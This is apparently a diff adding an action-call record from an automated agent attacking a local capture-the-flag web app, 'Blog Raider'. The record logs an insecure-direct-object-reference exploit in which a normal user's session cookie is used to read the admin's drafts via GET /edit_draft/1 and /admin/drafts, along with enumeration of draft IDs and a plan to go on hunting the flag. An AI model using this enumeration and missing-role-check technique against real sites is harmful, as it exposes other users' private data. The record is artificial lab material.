@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: save_evidence
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"save_evidence","command":"GET /edit_draft/1 ; GET /admin/drafts ; GET /edit_draft/2 (all with普通用户 session Cookie)","evidence_content":"IDOR 越权成立（目标 http://127.0.0.1:5003，攻击者身份 = 普通账号 raideruser01，session=.eJwlzjkO...）：\n\n【1】水平/跨主体越权读取他人草稿\n请求：GET /edit_draft/1 HTTP/1.1 / Host: 127.0.0.1:5003 / Cookie: session=.eJwlzjkO...(raideruser01)\n响应：HTTP/1.1 200 OK, Content-Length: 1869, form action=/edit_draft/1\n  \u003cinput name=\"title\" value=\"admin_draft\"\u003e（管理员草稿标题）\n  \u003ctextarea name=\"content\"\u003e（空）\n对照（自身资源）：GET /edit_draft/2 → 200, Content-Length: 1970, title=\"raideruser01 baseline draft\", content=\"Baseline draft created by raideruser01 for IDOR testing. marker=raideruser01-baseline\"\n对照（不存在资源）：GET /edit_draft/3..15 → 全部 404, Content-Length: 207\n判定：200 且 title=admin_draft 的对象不属于 raideruser01，仅凭整数 ID 即可读取，服务端未做对象级属主校验 → IDOR 成立。\n\n【2】管理草稿列表越权（垂直越权）\n请求：GET /admin/drafts HTTP/1.1 / Cookie: session=.eJwlzjkO...(raideruser01)\n响应：HTTP/1.1 200 OK, Content-Length: 1370, \u003ctitle\u003eadmin's Drafts\u003c/title\u003e，\u003ch2\u003eadmin's Drafts\u003c/h2\u003e，列表项 \u003ch3\u003eadmin_draft\u003c/h3\u003e\u003ca href=\"/edit_draft/1\"\u003eView and Edit\u003c/a\u003e\n说明：普通用户直接读取 admin 的草稿列表页（该路由未认证时 302→/?next=/admin/drafts→登录页），说明 /admin/drafts 仅校验登录不校验角色。\n\n【3】GET /api/drafts（带同一 Cookie）→ 404，确认该路径不存在（此前未认证时的 302 是兜底路由行为）。\n\n【4】边界：admin_draft 的 content 在 HTML 表单中为空，flag 不在该字段；下一步经由 /edit_draft/1 的 POST 写路径或 admin 身份接口继续获取 flag。","evidence_id":"idor_admin_draft_read","identifier":"save_idor_admin_draft_evidence","state_delta":"{\"nodes\": [{\"id\": \"host:127.0.0.1:5003\", \"type\": \"host\", \"attributes\": {\"app\": \"Blog Raider\", \"stack\": \"Flask/Werkzeug 3.0.6 Python 3.8.17\"}}, {\"id\": \"vuln:idor_edit_draft\", \"type\": \"vulnerability\", \"attributes\": {\"type\": \"IDOR\", \"endpoint\": \"GET /edit_draft/\u003cid\u003e\", \"impact\": \"读取他人及管理员草稿\"}}, {\"id\": \"vuln:admin_drafts_bf\", \"type\": \"vulnerability\", \"attributes\": {\"type\": \"Missing Role Check\", \"endpoint\": \"GET /admin/drafts\", \"impact\": \"普通用户读取 admin 草稿列表\"}}, {\"id\": \"cred:raideruser01\", \"type\": \"credential\", \"attributes\": {\"username\": \"raideruser01\", \"role\": \"normal\"}}], \"edges\": [{\"from\": \"host:127.0.0.1:5003\", \"type\": \"has_vulnerability\", \"to\": \"vuln:idor_edit_draft\"}, {\"from\": \"host:127.0.0.1:5003\", \"type\": \"has_vulnerability\", \"to\": \"vuln:admin_drafts_bf\"}, {\"from\": \"cred:raideruser01\", \"type\": \"enables\", \"to\": \"vuln:idor_edit_draft\"}]}","tool_call_id":"call_00_whh7m1s6a571ba1ikeedpo95","tool_name":"do_http_request"}
+```
+
